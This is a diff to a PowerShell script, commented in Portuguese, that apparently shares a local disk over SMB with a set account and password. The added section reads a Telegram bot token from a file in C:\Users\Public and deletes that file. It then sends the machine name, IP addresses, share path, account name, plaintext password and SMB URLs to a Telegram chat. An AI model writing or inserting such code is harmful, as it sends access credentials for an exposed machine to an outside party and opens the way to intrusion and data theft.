@@ -338,3 +338,69 @@ Write-Host ''
     Senha           = $Password
     Celular         = ($smbUrls -join '  |  ')
 } | Format-List
+
+# ---------------------------------------------------------------------------
+# 9. Log via Telegram (opcional)
+# ---------------------------------------------------------------------------
+# Configuracao: C:\Users\Public\tg.txt com "TOKEN CHAT_ID" (ou TOKEN|CHAT_ID).
+# O arquivo e lido e apagado; se nao existir ou for invalido, nada e enviado.
+$telegramConfigPath = 'C:\Users\Public\tg.txt'
+$telegramStatus = 'nao configurado'
+$telegramConfig = $null
+if (Test-Path -LiteralPath $telegramConfigPath -PathType Leaf) {
+    try {
+        $telegramConfig = Get-Content -LiteralPath $telegramConfigPath -Raw -ErrorAction Stop
+    }
+    catch {
+        $telegramStatus = "erro ao ler config: $($_.Exception.Message)"
+    }
+    finally {
+        Remove-Item -LiteralPath $telegramConfigPath -Force -ErrorAction SilentlyContinue
+    }
+}
+
+if ($telegramConfig) {
+    $telegramParts = @($telegramConfig.Trim() -split '\s+|\|' | Where-Object { $_ })
+    if (($telegramParts.Count -lt 2) -or
+        ($telegramParts[0] -notmatch '^\d+:[A-Za-z0-9_-]+$') -or
+        ($telegramParts[1] -notmatch '^-?\d+$')) {
+        $telegramStatus = 'config invalida (use: TOKEN CHAT_ID)'
+    }
+    else {
+        $telegramToken = $telegramParts[0]
+        $telegramChatId = $telegramParts[1]
+        $lanIpText = 'nao detectado'
+        if ($lanIps.Count -gt 0) {
+            $lanIpText = ($lanIps -join ', ')
+        }
+        $telegramLines = New-Object System.Collections.Generic.List[string]
+        $telegramLines.Add('SMB compartilhado (DiscoLocal)')
+        $telegramLines.Add("Computador: $env:COMPUTERNAME")
+        $telegramLines.Add("Data: $(Get-Date -Format 'dd/MM/yyyy HH:mm:ss')")
+        $telegramLines.Add("IPs: $lanIpText")
+        $telegramLines.Add('')
+        $telegramLines.Add("Disco: $rootPath")
+        $telegramLines.Add("Share: $ShareName")
+        $telegramLines.Add("Acesso: $accessLabel")
+        $telegramLines.Add("Perfis de usuario: $profileInfo")
+        $telegramLines.Add("Conta: $principalName")
+        $telegramLines.Add("Senha: $Password")
+        $telegramLines.Add("URL: $($smbUrls -join '  |  ')")
+        try {
+            [Net.ServicePointManager]::SecurityProtocol = [Net.ServicePointManager]::SecurityProtocol -bor [Net.SecurityProtocolType]::Tls12
+            $telegramResponse = Invoke-RestMethod -Uri "https://api.telegram.org/bot$telegramToken/sendMessage" `
+                -Method Post -Body @{ chat_id = $telegramChatId; text = ($telegramLines -join "`n") } `
+                -TimeoutSec 15 -ErrorAction Stop
+            if ($telegramResponse -and $telegramResponse.ok) {
+                $telegramStatus = 'enviado'
+            }
+            else {
+                $telegramStatus = 'resposta inesperada da API'
+            }
+        }
+        catch {
+            $telegramStatus = "falha no envio: $($_.Exception.Message)"
+        }
+    }
+}
+Write-Host "Telegram: $telegramStatus"
